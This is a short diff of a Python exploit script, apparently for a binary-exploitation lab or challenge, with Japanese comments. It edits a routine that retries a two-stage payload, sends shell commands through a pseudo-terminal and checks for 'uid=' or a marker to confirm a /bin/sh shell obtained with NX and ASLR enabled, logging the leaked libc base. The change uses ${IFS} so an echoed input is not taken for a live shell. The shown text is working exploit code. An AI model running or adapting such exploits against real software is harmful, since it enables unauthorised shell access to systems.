@@ -191,12 +191,14 @@ def pop_shell_nx(retries=12):
         tty.setraw(sfd)                              # 2 段目は raw で生バイトを read させる
         os.write(mfd, stage2)
         time.sleep(0.3)
-        os.write(mfd, f"id; hostname; echo {stage_marker(3)}\n".encode())
+        # 空白を ${IFS} にして 1 トークンで送る。シェルが動けば "MARKER OK" に展開されるが、
+        # 動かずに題材が入力を echo した場合は "${IFS}" が残るので、echo では判定文字列にならない。
+        os.write(mfd, f"id;hostname;echo${{IFS}}{stage_marker(3)}${{IFS}}OK\n".encode())
         time.sleep(0.5)
         out = read_for(mfd, t=0.8)
         p.kill(); os.close(mfd); os.close(sfd)
 
-        if stage_marker(3).encode() in out or b"uid=" in out:
+        if f"{stage_marker(3)} OK".encode() in out or b"uid=" in out:
             log.success("libc base = %#x", base)
             log.success("NX+ASLR 両有効のまま取得した /bin/sh の出力(try %d):\n%s",
                         attempt, out.decode(errors="replace").strip())
